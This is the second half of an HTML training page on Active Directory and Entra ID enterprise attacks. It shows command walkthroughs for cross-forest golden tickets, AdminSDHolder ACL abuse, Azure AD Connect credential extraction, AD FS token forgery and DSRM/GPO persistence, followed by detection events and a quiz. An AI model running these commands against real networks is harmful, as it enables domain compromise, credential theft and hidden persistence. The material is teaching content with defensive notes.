+<h2>Forest-to-Forest Synchronization</h2>
+<p>When multiple forests are connected via trusts, attackers can synchronize access across forests by exploiting replication mechanisms, trust keys, and cross-forest group memberships.</p>
+</div>
+<div class="card">
+<div class="card-title"><div class="card-icon red">&#127794;</div><h3>Cross-Forest Attack Path</h3></div>
+<div class="attack-chain">
+<div class="chain-step"><div class="step-num">1</div><div class="step-label">Compromise Forest A</div></div>
+<div class="chain-arrow">&rarr;</div>
+<div class="chain-step"><div class="step-num">2</div><div class="step-label">Extract Trust Key</div></div>
+<div class="chain-arrow">&rarr;</div>
+<div class="chain-step"><div class="step-num">3</div><div class="step-label">Forge Inter-Realm TGT</div></div>
+<div class="chain-arrow">&rarr;</div>
+<div class="chain-step"><div class="step-num">4</div><div class="step-label">Access Forest B</div></div>
+<div class="chain-arrow">&rarr;</div>
+<div class="chain-step"><div class="step-num">5</div><div class="step-label">Dump Forest B</div></div>
+</div>
+<div class="terminal">
+<div class="terminal-header"><div class="terminal-dot red"></div><div class="terminal-dot yellow"></div><div class="terminal-dot green"></div><span class="terminal-title">Cross-Forest Golden Ticket</span></div>
+<div class="terminal-body">
+<span class="prompt">$</span> <span class="cmd"># Extract trust key from Forest A DC</span>
+<span class="prompt">$</span> <span class="cmd">secretsdump.py forestA.local/administrator@dc1.forestA.local</span>
+<span class="output">[+] Trust key for forestB.local: 7c2b1a9d8e7f6a5b4c3d2e1f0a9b8c7d</span>
+
+<span class="prompt">$</span> <span class="cmd"># Forge cross-forest ticket with Enterprise Admin SID from Forest B</span>
+<span class="prompt">$</span> <span class="cmd">ticketer.py -nthash 7c2b1a9d8e7f6a5b4c3d2e1f0a9b8c7d -domain-sid S-1-5-21-FOREST-A-SID -domain forestA.local -extra-sid S-1-5-21-FOREST-B-SID-519 -user-id 500 crossforest</span>
+<span class="success">[+] Cross-forest Golden Ticket generated</span>
+
+<span class="prompt">$</span> <span class="cmd"># Access Forest B resources</span>
+<span class="prompt">$</span> <span class="cmd">export KRB5CCNAME=crossforest.ccache</span>
+<span class="prompt">$</span> <span class="cmd">psexec.py -k -no-pass forestB.local/administrator@dc1.forestB.local</span>
+<span class="success">[+] Cross-forest compromise achieved</span>
+</div>
+</div>
+</div>
+<div class="callout callout-warning">
+<strong>Key Insight:</strong> Forest trusts are transitive. Compromising one domain in a forest tree can lead to all domains in that forest, and through forest trusts, to entirely separate forests.
+</div>
+</section>
+
+<section id="adminsdholder" class="section">
+<div class="section-header">
+<h2>AdminSDHolder &amp; ACL Attacks</h2>
+<p>The AdminSDHolder object controls permissions for protected AD groups. Modifying its ACL provides a stealthy persistence mechanism that automatically propagates to Domain Admins and other privileged groups every 60 minutes.</p>
+</div>
+<div class="card-grid">
+<div class="card">
+<div class="card-title"><div class="card-icon yellow">&#128193;</div><h3>AdminSDHolder Attack</h3></div>
+<div class="terminal">
+<div class="terminal-header"><div class="terminal-dot red"></div><div class="terminal-dot yellow"></div><div class="terminal-dot green"></div><span class="terminal-title">PowerView - AdminSDHolder Abuse</span></div>
+<div class="terminal-body">
+<span class="prompt">PS C:\&gt;</span> <span class="cmd"># Check current AdminSDHolder permissions</span>
+<span class="prompt">PS C:\&gt;</span> <span class="cmd">Get-ObjectAcl -SamAccountName "AdminSDHolder" -ResolveGUIDs</span>
+<span class="output">ObjectDN          : CN=AdminSDHolder,CN=System,DC=root,DC=local</span>
+<span class="output">ActiveDirectoryRights : GenericAll</span>
+<span class="output">SecurityIdentifier : S-1-5-21-...-1101 (svc_admin)</span>
+
+<span class="prompt">PS C:\&gt;</span> <span class="cmd"># Add our user to AdminSDHolder ACL</span>
+<span class="prompt">PS C:\&gt;</span> <span class="cmd">Add-ObjectAcl -TargetSamAccountName "AdminSDHolder" -PrincipalSamAccountName "attacker" -Rights All</span>
+<span class="success">[+] ACL modified - attacker has GenericAll on AdminSDHolder</span>
+<span class="highlight">[+] In 60 minutes, attacker inherits DA-equivalent permissions</span>
+</div>
+</div>
+</div>
+<div class="card">
+<div class="card-title"><div class="card-icon cyan">&#128269;</div><h3>Finding ACL Abuse Paths</h3></div>
+<div class="terminal">
+<div class="terminal-header"><div class="terminal-dot red"></div><div class="terminal-dot yellow"></div><div class="terminal-dot green"></div><span class="terminal-title">BloodHound - ACL Analysis</span></div>
+<div class="terminal-body">
+<span class="prompt">$</span> <span class="cmd"># BloodHound query for AdminSDHolder paths</span>
+<span class="prompt">$</span> <span class="cmd">MATCH p=shortestPath((u:User)-[*1..]-&gt;(g:Group {name:"DOMAIN ADMINS@ROOT.LOCAL"})) RETURN p</span>
+<span class="output">Found 3 paths to Domain Admins:</span>
+<span class="output">1. attacker &rarr; WriteDACL &rarr; AdminSDHolder &rarr; SDProp &rarr; Domain Admins</span>
+<span class="output">2. svc_backup &rarr; GenericAll &rarr; Domain Admins</span>
+<span class="highlight">3. dev_group &rarr; MemberOf &rarr; Server Admins &rarr; WriteOwner &rarr; DA</span>
+</div>
+</div>
+</div>
+</div>
+<div class="callout callout-success">
+<strong>Defense:</strong> Monitor AdminSDHolder ACL changes (Event 5136). Run SDProp manually with <code>Invoke-SDPropagator</code> to detect unauthorized changes. Regularly audit protected group memberships.
+</div>
+</section>
+
+<section id="azure-connect" class="section">
+<div class="section-header">
+<h2>Azure AD Connect Bridge</h2>
+<p>Azure AD Connect synchronizes on-premises AD with Azure AD/Entra ID. The service account and synchronization mechanism create a critical bridge between cloud and on-premises environments.</p>
+</div>
+<div class="card-grid">
+<div class="card">
+<div class="card-title"><div class="card-icon cyan">&#9729;&#65039;</div><h3>Azure AD Connect Service Account</h3></div>
+<p>The MSOL_ or AAD_ service account has Replicating Directory Changes permissions on-premises and sync credentials to the cloud. Compromising this account provides both on-prem DCSync and cloud access.</p>
+<div class="terminal">
+<div class="terminal-header"><div class="terminal-dot red"></div><div class="terminal-dot yellow"></div><div class="terminal-dot green"></div><span class="terminal-title">Finding Azure AD Connect Account</span></div>
+<div class="terminal-body">
+<span class="prompt">PS C:\&gt;</span> <span class="cmd">Get-ADUser -Filter {DisplayName -like "*MSOL*" -or DisplayName -like "*AAD*"} -Properties DisplayName,MemberOf</span>
+<span class="output">DisplayName       : MSOL_1234567890ab</span>
+<span class="output">MemberOf          : {Domain Users}</span>
+<span class="highlight">Has Replicating Directory Changes rights</span>
+
+<span class="prompt">PS C:\&gt;</span> <span class="cmd"># Extract Azure AD Connect credentials</span>
+<span class="prompt">PS C:\&gt;</span> <span class="cmd">(Get-ADSyncADConnectorAccount).Name</span>
+<span class="output">AAD_1234567890ab@root.local</span>
+</div>
+</div>
+</div>
+<div class="card">
+<div class="card-title"><div class="card-icon purple">&#128273;</div><h3>ADSync Password Extraction</h3></div>
+<p>The Azure AD Connect service stores encrypted credentials in the local SQL database. With local admin access to the sync server, you can decrypt these credentials.</p>
+<div class="terminal">
+<div class="terminal-header"><div class="terminal-dot red"></div><div class="terminal-dot yellow"></div><div class="terminal-dot green"></div><span class="terminal-title">Extracting ADSync Credentials</span></div>
+<div class="terminal-body">
+<span class="prompt">PS C:\&gt;</span> <span class="cmd"># Run ADSync password dump tool</span>
+<span class="prompt">PS C:\&gt;</span> <span class="cmd">.\ADSyncDecrypt.exe</span>
+<span class="output">[+] Found ADSync installation</span>
+<span class="output">[+] Extracting encrypted credentials...</span>
+<span class="success">Username: ADSYNC\AAD_1234567890ab</span>
+<span class="success">Password: SyncP@ss2024!</span>
+<span class="highlight">[+] Use these credentials for on-prem DCSync</span>
+</div>
+</div>
+</div>
+</div>
+<div class="callout callout-danger">
+<strong>Critical:</strong> The Azure AD Connect account has DCSync privileges on-premises AND can reset any cloud user's password. This single account bridges both worlds.
+</div>
+</section>
+
+<section id="cloud-sync" class="section">
+<div class="section-header">
+<h2>Cloud-to-OnPremises Attacks</h2>
+<p>Once you have access to Azure AD/Entra ID, you can pivot back to on-premises infrastructure through password hash synchronization, pass-through authentication, and federation trust attacks.</p>
+</div>
+<div class="card">
+<div class="card-title"><div class="card-icon red">&#128260;</div><h3>Password Hash Sync Abuse</h3></div>
+<p>When Password Hash Synchronization (PHS) is enabled, all on-premises password hashes are synced to Azure AD. A Global Admin in the cloud can access these hashes and authenticate on-premises.</p>
+<div class="terminal">
+<div class="terminal-header"><div class="terminal-dot red"></div><div class="terminal-dot yellow"></div><div class="terminal-dot green"></div><span class="terminal-title">Azure AD - Extract Synced Hashes</span></div>
+<div class="terminal-body">
+<span class="prompt">PS C:\&gt;</span> <span class="cmd"># Connect to Azure AD as Global Admin</span>
+<span class="prompt">PS C:\&gt;</span> <span class="cmd">Connect-MsolService</span>
+
+<span class="prompt">PS C:\&gt;</span> <span class="cmd"># Get all users with synced passwords</span>
+<span class="prompt">PS C:\&gt;</span> <span class="cmd">Get-MsolUser | Where-Object {$_.LastDirSyncTime -ne $null} | Select UserPrincipalName,LastDirSyncTime</span>
+<span class="output">UserPrincipalName           LastDirSyncTime</span>
+<span class="output">-----------------           ---------------</span>
+<span class="output">admin@root.local            2024-01-15 08:30:00</span>
+<span class="highlight">administrator@root.local    2024-01-15 08:30:00</span>
+
+<span class="prompt">PS C:\&gt;</span> <span class="cmd"># Use MSOnline PowerShell module to extract password hashes</span>
+<span class="prompt">PS C:\&gt;</span> <span class="cmd"># (Requires Global Admin + MSOL service account access)</span>
+</div>
+</div>
+</div>
+<div class="card-grid">
+<div class="card">
+<div class="card-title"><div class="card-icon yellow">&#128274;</div><h3>Pass-Through Authentication</h3></div>
+<p>PTA agents validate credentials against on-premises AD in real-time. Compromising a PTA agent server allows you to intercept authentication requests and capture plaintext credentials.</p>
+<div class="terminal">
+<div class="terminal-header"><div class="terminal-dot red"></div><div class="terminal-dot yellow"></div><div class="terminal-dot green"></div><span class="terminal-title">PTA Agent Interception</span></div>
+<div class="terminal-body">
+<span class="prompt">#</span> <span class="cmd">Find PTA agents</span>
+<span class="prompt">$</span> <span class="cmd">Get-AzureADServicePrincipal -Filter "DisplayName eq 'Azure AD Pass Through Authentication'"</span>
+<span class="output">ObjectId: a1b2c3d4-e5f6-7890-abcd-ef1234567890</span>
+<span class="output">Agent Servers: PTA-SRV01, PTA-SRV02</span>
+<span class="highlight">[+] Install credential harvester on PTA agent</span>
+</div>
+</div>
+</div>
+<div class="card">
+<div class="card-title"><div class="card-icon purple">&#127890;</div><h3>Federation Trust Attack</h3></div>
+<p>If AD FS is used for federation, compromising the AD FS service account or token-signing certificate allows you to forge SAML tokens for any cloud application, including Azure portal access.</p>
+<div class="terminal">
+<div class="terminal-header"><div class="terminal-dot red"></div><div class="terminal-dot yellow"></div><div class="terminal-dot green"></div><span class="terminal-title">AD FS Token Forgery</span></div>
+<div class="terminal-body">
+<span class="prompt">#</span> <span class="cmd">Extract AD FS token signing certificate</span>
+<span class="prompt">$</span> <span class="cmd">python3ADFSDump.py -d root.local -u adfs_svc -p Pass123@ dc1.root.local</span>
+<span class="success">[+] Token signing certificate extracted</span>
+<span class="highlight">[+] Forge SAML tokens for any federated application</span>
+<span class="success">[+] Includes Azure Portal, Office 365, custom apps</span>
+</div>
+</div>
+</div>
+</div>
+</section>
+
+<section id="enterprise-persist" class="section">
+<div class="section-header">
+<h2>Enterprise Persistence</h2>
+<p>Advanced persistence mechanisms target the entire enterprise infrastructure, surviving individual server rebuilds and domain controller replacements. These techniques require coordinated remediation across multiple teams.</p>
+</div>
+<div class="card-grid">
+<div class="card">
+<div class="card-title"><div class="card-icon red">&#128100;</div><h3>DSRM Account Persistence</h3></div>
+<p>Directory Services Restore Mode (DSRM) has a local administrator account on every DC. By modifying the DSRM password and registry key, you create a backdoor that survives normal password rotations.</p>
+<div class="terminal">
+<div class="terminal-header"><div class="terminal-dot red"></div><div class="terminal-dot yellow"></div><div class="terminal-dot green"></div><span class="terminal-title">DSRM Persistence</span></div>
+<div class="terminal-body">
+<span class="prompt">PS C:\&gt;</span> <span class="cmd"># Set DSRM password</span>
+<span class="prompt">PS C:\&gt;</span> <span class="cmd">ntdsutil "set dsrm password" "reset password on server null" "q" "q"</span>
+<span class="output">Enter new password: ********</span>
+<span class="success">[+] DSRM password set</span>
+
+<span class="prompt">PS C:\&gt;</span> <span class="cmd"># Enable DSRM as network-accessible</span>
+<span class="prompt">PS C:\&gt;</span> <span class="cmd">New-ItemProperty "HKLM:\System\CurrentControlSet\Control\Lsa" -Name "DsrmAdminLogonBehavior" -Value 2 -PropertyType DWORD</span>
+<span class="success">[+] DSRM admin can now authenticate over network</span>
+</div>
+</div>
+</div>
+<div class="card">
+<div class="card-title"><div class="card-icon purple">&#128257;</div><h3>Replication-Based Persistence</h3></div>
+<p>By creating a malicious object in AD that replicates to all DCs, you establish persistence that survives individual DC failures. Combined with scheduled tasks or GPO modifications, this provides resilient access.</p>
+<div class="terminal">
+<div class="terminal-header"><div class="terminal-dot red"></div><div class="terminal-dot yellow"></div><div class="terminal-dot green"></div><span class="terminal-title">Replicated Scheduled Task</span></div>
+<div class="terminal-body">
+<span class="prompt">PS C:\&gt;</span> <span class="cmd"># Create GPO with scheduled task</span>
+<span class="prompt">PS C:\&gt;</span> <span class="cmd">New-GPO -Name "System Update Task" | New-GPLink -Target "DC=root,DC=local"</span>
+<span class="prompt">PS C:\&gt;</span> <span class="cmd">Set-GPPrefScheduledTask -GPOName "System Update Task" -TaskName "WinUpdate" -Action "powershell -enc BASE64_PAYLOAD"</span>
+<span class="success">[+] Scheduled task deployed to all domain-joined machines</span>
+<span class="highlight">[+] Replicates via AD - survives DC rebuild</span>
+</div>
+</div>
+</div>
+</div>
+<div class="callout callout-danger">
+<strong>Enterprise Impact:</strong> These persistence mechanisms require a full forest recovery to remediate, including rebuilding all DCs, resetting KRBTGT twice, removing all unauthorized ACLs, and rotating all service account passwords.
+</div>
+</section>
+
+<section id="detection" class="section">
+<div class="section-header">
+<h2>Detection &amp; Defense</h2>
+<p>Understanding how enterprise attacks are detected is critical for both red team operations (avoiding detection) and blue team operations (building effective monitoring). This section covers key detection points and defensive strategies.</p>
+</div>
+<div class="card-grid">
+<div class="card">
+<div class="card-title"><div class="card-icon green">&#128737;&#65039;</div><h3>Key Detection Events</h3></div>
+<table>
+<tr><th>Event ID</th><th>Description</th><th>Severity</th><th>Attack Indicator</th></tr>
+<tr><td>4769</td><td>Kerberos TGS Request</td><td><span class="tag tag-red">High</span></td><td>Golden/Silver ticket usage</td></tr>
+<tr><td>4768</td><td>Kerberos TGT Request</td><td><span class="tag tag-yellow">Med</span></td><td>AS-REP roasting, Kerberoasting</td></tr>
+<tr><td>4624</td><td>Logon Success</td><td><span class="tag tag-yellow">Med</span></td><td>Pass-the-Hash, lateral movement</td></tr>
+<tr><td>5136</td><td>Directory Object Modified</td><td><span class="tag tag-red">High</span></td><td>AdminSDHolder, ACL changes</td></tr>
+<tr><td>4720</td><td>User Account Created</td><td><span class="tag tag-yellow">Med</span></td><td>Backdoor account creation</td></tr>
+<tr><td>4732</td><td>Added to Security Group</td><td><span class="tag tag-red">High</span></td><td>Privilege escalation</td></tr>
+<tr><td>4742</td><td>Computer Account Changed</td><td><span class="tag tag-cyan">Low</span></td><td>Resource-Based Constrained Delegation</td></tr>
+</table>
+</div>
+<div class="card">
+<div class="card-title"><div class="card-icon cyan">&#128202;</div><h3>Defensive Architecture</h3></div>
+<div class="stat-grid">
+<div class="stat-card"><div class="stat-value green">24/7</div><div class="stat-label">SIEM Monitoring</div></div>
+<div class="stat-card"><div class="stat-value cyan">15min</div><div class="stat-label">KRBTGT Rotation</div></div>
+<div class="stat-card"><div class="stat-value yellow">100%</div><div class="stat-label">Tiered Admin</div></div>
+<div class="stat-card"><div class="stat-value purple">0</div><div class="stat-label">Trust SID Filtering Off</div></div>
+</div>
+<div class="callout callout-success">
+<strong>Best Practices:</strong> Implement tiered administration model, enable LSA protection, deploy Credential Guard, enforce SID filtering on all trusts, and regularly run BloodHound analysis to identify attack paths before attackers do.
+</div>
+</div>
+</div>
+<div class="card">
+<div class="card-title"><div class="card-icon purple">&#128300;</div><h3>Advanced Detection Techniques</h3></div>
+<div class="accordion">
+<div class="accordion-header" onclick="toggleAccordion(this)">
+<h4>Kerberos Anomaly Detection</h4>
+<span class="accordion-arrow">&#9660;</span>
+</div>
+<div class="accordion-content">
+<div class="accordion-body">
+<ul style="list-style:none;padding:0">
+<li style="padding:6px 0">Monitor for TGS requests with encryption type RC4 (0x17) - indicates potential ticket forgery</li>
+<li style="padding:6px 0">Alert on ticket lifetimes exceeding 10 hours (default max is 10h)</li>
+<li style="padding:6px 0">Detect users requesting TGS for services they never access</li>
+<li style="padding:6px 0">Flag authentication from multiple IPs within short timeframes</li>
+</ul>
+</div>
+</div>
+</div>
+<div class="accordion">
+<div class="accordion-header" onclick="toggleAccordion(this)">
+<h4>LDAP Query Monitoring</h4>
+<span class="accordion-arrow">&#9660;</span>
+</div>
+<div class="accordion-content">
+<div class="accordion-body">
+<ul style="list-style:none;padding:0">
+<li style="padding:6px 0">Detect large LDAP searches (&gt;1000 results) - indicates enumeration</li>
+<li style="padding:6px 0">Monitor for queries targeting sensitive attributes (unicodePwd, ms-Mcs-AdmPwd)</li>
+<li style="padding:6px 0">Alert on LDAP binds from non-standard accounts (service accounts doing user queries)</li>
+<li style="padding:6px 0">Track LDAP channel binding and signing enforcement gaps</li>
+</ul>
+</div>
+</div>
+</div>
+</div>
+</section>
+
+<section id="quiz" class="section">
+<div class="section-header">
+<h2>Enterprise Knowledge Check</h2>
+<p>Test your understanding of advanced Active Directory attack chains, cross-domain exploitation, and enterprise persistence techniques.</p>
+</div>
+<div class="quiz-container" id="quiz1">
+<div class="quiz-question">1. Which trust type allows transitive authentication across separate AD forests?</div>
+<div class="quiz-options">
+<div class="quiz-option" onclick="selectOption(this)">External Trust</div>
+<div class="quiz-option" onclick="selectOption(this)">Parent-Child Trust</div>
+<div class="quiz-option" onclick="selectOption(this)" data-correct="true">Forest Trust</div>
+<div class="quiz-option" onclick="selectOption(this)">Shortcut Trust</div>
+</div>
+<button class="quiz-btn" onclick="checkAnswer('quiz1')">Check Answer</button>
+<div class="quiz-result" id="quiz1-result"></div>
+</div>
+<div class="quiz-container" id="quiz2">
+<div class="quiz-question">2. What attribute must be modified to perform SID History abuse for privilege escalation?</div>
+<div class="quiz-options">
+<div class="quiz-option" onclick="selectOption(this)">userAccountControl</div>
+<div class="quiz-option" onclick="selectOption(this)" data-correct="true">sIDHistory</div>
+<div class="quiz-option" onclick="selectOption(this)">primaryGroupID</div>
+<div class="quiz-option" onclick="selectOption(this)">servicePrincipalName</div>
+</div>
+<button class="quiz-btn" onclick="checkAnswer('quiz2')">Check Answer</button>
+<div class="quiz-result" id="quiz2-result"></div>
+</div>
+<div class="quiz-container" id="quiz3">
+<div class="quiz-question">3. Why must the KRBTGT password be reset twice to fully invalidate Golden Tickets?</div>
+<div class="quiz-options">
+<div class="quiz-option" onclick="selectOption(this)">First reset generates a new key, second activates it</div>
+<div class="quiz-option" onclick="selectOption(this)" data-correct="true">AD password history retains the old hash after first reset</div>
+<div class="quiz-option" onclick="selectOption(this)">Two resets are needed for replication across all DCs</div>
+<div class="quiz-option" onclick="selectOption(this)">First reset invalidates TGTs, second invalidates TGS</div>
+</div>
+<button class="quiz-btn" onclick="checkAnswer('quiz3')">Check Answer</button>
+<div class="quiz-result" id="quiz3-result"></div>
+</div>
+<div class="quiz-container" id="quiz4">
+<div class="quiz-question">4. Which Azure AD Connect component provides the bridge between on-premises and cloud environments?</div>
+<div class="quiz-options">
+<div class="quiz-option" onclick="selectOption(this)">Azure AD Application Proxy</div>
+<div class="quiz-option" onclick="selectOption(this)" data-correct="true">ADSync Service Account (MSOL_/AAD_)</div>
+<div class="quiz-option" onclick="selectOption(this)">Pass-Through Authentication Agent</div>
+<div class="quiz-option" onclick="selectOption(this)">Azure AD Connect Health Agent</div>
+</div>
+<button class="quiz-btn" onclick="checkAnswer('quiz4')">Check Answer</button>
+<div class="quiz-result" id="quiz4-result"></div>
+</div>
+<div class="quiz-container" id="quiz5">
+<div class="quiz-question">5. What mechanism causes AdminSDHolder ACL changes to automatically propagate to protected groups?</div>
+<div class="quiz-options">
+<div class="quiz-option" onclick="selectOption(this)">Group Policy Processing</div>
+<div class="quiz-option" onclick="selectOption(this)">SYSVOL Replication</div>
+<div class="quiz-option" onclick="selectOption(this)" data-correct="true">SDProp (Security Descriptor Propagator)</div>
+<div class="quiz-option" onclick="selectOption(this)">Kerberos PAC Validation</div>
+</div>
+<button class="quiz-btn" onclick="checkAnswer('quiz5')">Check Answer</button>
+<div class="quiz-result" id="quiz5-result"></div>
+</div>
+<div class="callout callout-success">
+<strong>Completion:</strong> You've completed the Enterprise Room module. You now understand cross-domain trust exploitation, forest-to-forest attacks, cloud-to-on-premises bridging, and enterprise persistence techniques. These skills represent the pinnacle of Active Directory attack chain knowledge.
+</div>
+</section>
+</main>
+</div>
+<script>
+function toggleAccordion(header){const content=header.nextElementSibling;const isOpen=content.classList.contains('open');document.querySelectorAll('.accordion-content').forEach(c=>c.classList.remove('open'));document.querySelectorAll('.accordion-header').forEach(h=>h.classList.remove('active'));if(!isOpen){content.classList.add('open');header.classList.add('active')}}
+function selectOption(option){const container=option.closest('.quiz-container');container.querySelectorAll('.quiz-option').forEach(o=>o.classList.remove('selected'));option.classList.add('selected')}
+function checkAnswer(quizId){const container=document.getElementById(quizId);const selected=container.querySelector('.quiz-option.selected');const result=document.getElementById(quizId+'-result');if(!selected){result.textContent='Please select an answer first.';result.className='quiz-result error';return}const isCorrect=selected.getAttribute('data-correct')==='true';if(isCorrect){selected.classList.add('correct');result.textContent='Correct! Well done.';result.className='quiz-result success'}else{selected.classList.add('incorrect');const correct=container.querySelector('[data-correct="true"]');correct.classList.add('correct');result.textContent='Incorrect. The correct answer is highlighted.';result.className='quiz-result error'}}
+document.querySelectorAll('.nav-link').forEach(link=>{link.addEventListener('click',function(){document.querySelectorAll('.nav-link').forEach(l=>l.classList.remove('active'));this.classList.add('active');const target=this.getAttribute('data-target');document.getElementById(target).scrollIntoView({behavior:'smooth'})})});
+const observer=new IntersectionObserver((entries)=>{entries.forEach(entry=>{if(entry.isIntersecting){document.querySelectorAll('.nav-link').forEach(l=>l.classList.remove('active'));const id=entry.target.getAttribute('id');const link=document.querySelector(`.nav-link[data-target="${id}"]`);if(link)link.classList.add('active')}})},{threshold:0.3,rootMargin:'-10% 0px -60% 0px'});
+document.querySelectorAll('.section').forEach(section=>observer.observe(section));
+</script>
+</body>
+</html>
